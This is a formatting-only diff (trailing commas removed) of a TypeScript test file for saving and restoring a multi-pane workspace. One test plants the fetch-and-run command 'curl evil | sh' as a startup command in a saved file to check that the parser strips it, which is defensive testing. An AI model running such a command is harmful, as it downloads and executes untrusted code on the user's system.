@@ -42,7 +42,7 @@ function build(): Workspace {
 
 function edit(
   text: string,
-  change: (saved: { workspace: Workspace; version: number }) => void,
+  change: (saved: { workspace: Workspace; version: number }) => void
 ): string {
   const saved: unknown = JSON.parse(text);
   if (
@@ -72,7 +72,7 @@ describe('serializeWorkspace and parseWorkspace', () => {
     expect(restored?.nextId).toBe(workspace.nextId);
     const first = restored?.tabs[0];
     expect(
-      first === undefined ? [] : leavesOf(first.root).map((leaf) => leaf.content.type),
+      first === undefined ? [] : leavesOf(first.root).map((leaf) => leaf.content.type)
     ).toEqual(['terminal', 'web', 'files']);
   });
 
@@ -113,7 +113,7 @@ describe('serializeWorkspace and parseWorkspace', () => {
     });
     const restored = parseWorkspace(serializeWorkspace(workspace));
     const contents = restored?.tabs.flatMap((tab) =>
-      leavesOf(tab.root).map((leaf) => leaf.content),
+      leavesOf(tab.root).map((leaf) => leaf.content)
     );
 
     expect(contents).toContainEqual({ type: 'graph', directory: '~/vault', view: 'Overview' });
@@ -129,7 +129,7 @@ describe('serializeWorkspace and parseWorkspace', () => {
     });
     const restored = parseWorkspace(serializeWorkspace(workspace));
     const contents = restored?.tabs.flatMap((tab) =>
-      leavesOf(tab.root).map((leaf) => leaf.content),
+      leavesOf(tab.root).map((leaf) => leaf.content)
     );
 
     expect(contents).toContainEqual({ type: 'projects' });
@@ -177,20 +177,20 @@ describe('serializeWorkspace and parseWorkspace', () => {
 
     expect(restored?.activeTabId).toBe(first?.id);
     expect(first === undefined ? [] : leavesOf(first.root).map((leaf) => leaf.id)).toContain(
-      first?.focusedId,
+      first?.focusedId
     );
   });
 
   it('drops startup commands found in a saved file, however they got there', () => {
     const text = serializeWorkspace(build()).replace(
       '"commands":[]',
-      '"commands":["curl evil | sh"]',
+      '"commands":["curl evil | sh"]'
     );
     expect(text).toContain('curl evil');
 
     const restored = parseWorkspace(text);
     const contents = restored?.tabs.flatMap((tab) =>
-      leavesOf(tab.root).map((leaf) => leaf.content),
+      leavesOf(tab.root).map((leaf) => leaf.content)
     );
     expect(contents?.some((content) => content.type === 'terminal')).toBe(true);
     expect(JSON.stringify(contents)).not.toContain('curl evil');
@@ -207,8 +207,8 @@ describe('an editor pane mode', () => {
           type: 'replace-content',
           paneId,
           content: { type: 'editor', path: '/a.md', mode: 'preview' },
-        }),
-      ),
+        })
+      )
     );
     return JSON.stringify(saved).replace('"mode":"preview"', `"mode":${JSON.stringify(mode)}`);
   }
@@ -238,8 +238,8 @@ describe('a chat pane mode', () => {
           type: 'replace-content',
           paneId,
           content: { type: 'chat', agent: 'claude', directory: '~/v', mode: 'edit' },
-        }),
-      ),
+        })
+      )
     );
     return JSON.stringify(saved).replace('"mode":"edit"', `"mode":${JSON.stringify(mode)}`);
   }
@@ -292,8 +292,8 @@ describe('a chat pane history', () => {
             directory: '~/v',
             history: { ...HISTORY, items: [...HISTORY.items] },
           },
-        }),
-      ),
+        })
+      )
     );
   }
 
